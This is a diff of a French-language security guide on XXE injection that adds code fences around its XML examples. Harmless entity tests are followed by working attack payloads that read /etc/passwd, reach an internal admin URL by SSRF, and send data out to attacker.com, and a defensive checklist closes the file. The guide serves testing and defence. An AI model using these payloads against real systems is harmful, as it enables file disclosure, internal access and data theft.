@@ -72,41 +72,46 @@ Exemple générique :
 ## 🧪 Payloads neutres (non dangereux)
 
 1. Vérifier que le parseur accepte les DOCTYPE
-xml
+```xml
 <?xml version="1.0"?>
 <!DOCTYPE test [ <!ENTITY harmless "Hello"> ]>
 <test>&harmless;</test>
-
+```
 2. Vérifier la résolution d’entités internes
-xml
+```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [ <!ENTITY check "OK"> ]>
 <foo>&check;</foo>
+```
 
 ## 🚫 Payloads dangereux
 
 1. Lecture de fichier local
-
+```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
   <!ENTITY xxe SYSTEM "file:///etc/passwd">
 ]>
 <foo>&xxe;</foo>
+```
 
 2. SSRF interne
-
+```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
   <!ENTITY xxe SYSTEM "http://localhost:3000/admin">
 ]>
 <foo>&xxe;</foo>
-3. Exfiltration vers un serveur externe
+```
 
+3. Exfiltration vers un serveur externe
+```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
   <!ENTITY xxe SYSTEM "http://attacker.com/?data=file:///etc/passwd">
 ]>
 <foo>&xxe;</foo>
+```
 
 # 🛡️ Liste de vérification (optionnel)
 [ ] Désactiver la résolution d’entités externes
